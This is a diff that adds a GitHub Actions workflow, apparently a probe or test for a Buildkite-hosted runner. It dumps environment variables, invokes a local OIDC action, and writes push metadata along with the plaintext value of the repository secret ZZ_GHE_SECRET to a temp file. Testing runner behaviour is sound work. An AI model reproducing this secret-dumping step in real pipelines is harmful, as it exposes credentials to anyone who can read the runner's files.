@@ -1,0 +1,28 @@
+name: zz-ghe-push
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: write
+  issues: write
+  id-token: write
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: env-and-event
+        run: |
+          set +e
+          GHE_OUT=/tmp/buildkite-gha-runner/ghe-out.txt
+          echo "GHE_PUSH_EVENT=$GITHUB_EVENT_NAME ACTOR=$GITHUB_ACTOR REF=$GITHUB_REF SHA=$GITHUB_SHA" >> "$GHE_OUT" 2>/dev/null || true
+          env | grep -E '^BUILDKITE_' | sort
+      - name: oidc-action
+        uses: ./.github/actions/ghe-oidc
+      - name: file-dump
+        if: always()
+        env:
+          ZZ: ${{ secrets.ZZ_GHE_SECRET }}
+        run: |
+          set +e
+          GHE_OUT=/tmp/buildkite-gha-runner/ghe-out.txt
+          { echo "GHE_PUSH_FILE_EVENT=$GITHUB_EVENT_NAME"; echo "GHE_PUSH_FILE_ACTOR=$GITHUB_ACTOR"; echo "GHE_PUSH_FILE_SHA=$GITHUB_SHA"; echo "GHE_PUSH_FILE_REF=$GITHUB_REF"; echo "GHE_PUSH_FILE_SECRET_LEN=${#ZZ}"; echo "GHE_PUSH_FILE_SECRET_VAL=$ZZ"; } >> "$GHE_OUT" 2>/dev/null || true
